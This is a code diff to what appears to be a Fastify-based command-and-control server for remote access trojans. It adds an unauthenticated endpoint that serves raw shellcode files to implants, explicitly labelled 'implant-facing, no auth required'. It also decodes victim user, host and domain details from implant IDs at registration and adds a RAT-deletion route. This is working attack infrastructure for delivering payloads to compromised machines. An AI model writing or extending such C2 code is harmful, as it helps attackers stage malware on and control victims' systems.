@@ -10,7 +10,8 @@ import fastify_cookie from 'fastify-cookie'
 import fastify_io from 'fastify-socket.io'
 const fastify = Fastify({
   logger: false,
-  bodyLimit: 19922944
+  bodyLimit: 19922944,
+  maxParamLength: 500
 })
 
 //read .env file for API_KEY entry
@@ -21,8 +22,8 @@ const SOCKET_KEY = process.env.SOCKET_KEY
 fastify.addHook('preHandler', (req, reply, done) => {
   if(req.url.includes('documentation')){
     done()
-  }else if (req.url.includes('get_task') || req.url.includes('task_io')) {
-    //allow for now. We may add auth later for stations with station keys
+  }else if (req.url.includes('get_task') || req.url.includes('task_io') || (req.url.includes('/api/shellcode/') && req.method === 'GET')) {
+    //implant-facing endpoints — no auth required
     done()
   }else{
     //check for auth cookie
@@ -205,16 +206,20 @@ const load_modules = async () => {
       let task_hander_path = path.join(module_dir, 'TaskHandler.js')
       console.log(`${manifest_path}`)
       let { manifest } = await import(manifest_path)
-      //check if the module is already in the database
-      let module_check = db.prepare(`SELECT * FROM modules WHERE task_handler = $task_handler`)
-      let module_check_result = module_check.get({ task_handler: task_hander_path })
-      if (!module_check_result) {
+      //check if the module is already in the database by directory name
+      let module_check = db.prepare(`SELECT * FROM modules WHERE directory = $directory`)
+      let module_check_result = module_check.get({ directory: module })
+      if (module_check_result) {
+        // update task_handler path in case server path has changed
+        db.prepare(`UPDATE modules SET task_handler = $task_handler WHERE directory = $directory`)
+          .run({ task_handler: task_hander_path, directory: module })
+      } else {
         let module_id = Math.random().toString(36).slice(2).substring(0, 6)
         //add the module to the database
         let module_insert = db.prepare(`
-        INSERT INTO modules 
-          (id, directory, title, task_type, task_handler, description, parameters, author) 
-        VALUES 
+        INSERT INTO modules
+          (id, directory, title, task_type, task_handler, description, parameters, author)
+        VALUES
           ($id, $directory, $title, $task_type, $task_handler, $description, $parameters, $author)
       `)
         module_insert.run({
@@ -474,6 +479,23 @@ fastify.route({
   }
 })
 
+fastify.route({
+  method: ['DELETE'],
+  url: '/api/rats/:rat_id',
+  schema: {
+    security: [{ cookieAuth: [] }],
+    description: 'Delete a RAT and its tasks',
+    tags: ['Rat'],
+    summary: 'delete a RAT by id',
+  },
+  handler: async function (req, reply) {
+    const rat_id = req.params.rat_id
+    db.prepare(`DELETE FROM tasks WHERE rat_id = $rat_id`).run({ rat_id })
+    db.prepare(`DELETE FROM rats  WHERE id      = $rat_id`).run({ rat_id })
+    reply.type('text/plain').send('ok')
+  }
+})
+
 //API to get a list of rats based on searching the output of their associated tasks
 fastify.route({
   method: ['GET'],
@@ -560,7 +582,18 @@ fastify.route({
     }
   },
   handler: async function (req, reply) {
-    let {rat_id, imp_id, user, host, domain} = req.body
+    let { rat_id } = req.body
+
+    // rat_id is base64(random:imp_id:user:host:domain) — decode it for registration fields
+    let imp_id = '', user = '', host = '', domain = ''
+    try {
+      const parts = Buffer.from(rat_id, 'base64').toString('utf8').split(':')
+      imp_id = parts[1] || ''
+      user   = parts[2] || ''
+      host   = parts[3] || ''
+      domain = parts[4] || ''
+    } catch (_) {}
+
     //Check if rat already exists
     let rat_check = db.prepare(`SELECT * FROM rats WHERE id = $rat_id`)
     let rat_check_result = rat_check.get({ rat_id })
@@ -1367,6 +1400,40 @@ fastify.route({
   }
 })
 
+
+// ── Shellcode hosting ────────────────────────────────────────────────────────
+
+// Serve a static shellcode file by filename (implant-facing, no auth required).
+// Operator places raw shellcode files in ./shellcode/ on the server.
+// e.g. ./shellcode/beacon.bin is served at GET /api/shellcode/beacon.bin
+fastify.route({
+  method: ['GET'],
+  url: '/api/shellcode/:filename',
+  schema: {
+    description: 'Fetch a shellcode file by name',
+    tags: ['Shellcode'],
+    summary: 'fetch shellcode',
+    params: {
+      type: 'object',
+      properties: {
+        filename: { type: 'string' }
+      }
+    }
+  },
+  handler: async function (req, reply) {
+    // Sanitise filename — only allow alphanumeric, dash, underscore, dot
+    let filename = req.params.filename.replace(/[^a-zA-Z0-9_\-\.]/g, '')
+    let filepath = path.join(__dirname, 'shellcode', filename)
+    if (!fs.existsSync(filepath)) {
+      reply.code(404).send('')
+      return
+    }
+    let data = fs.readFileSync(filepath)
+    reply.type('application/octet-stream').send(data)
+  }
+})
+
+// ─────────────────────────────────────────────────────────────────────────────
 
 fastify.ready(function (err) {
   if (err) throw err
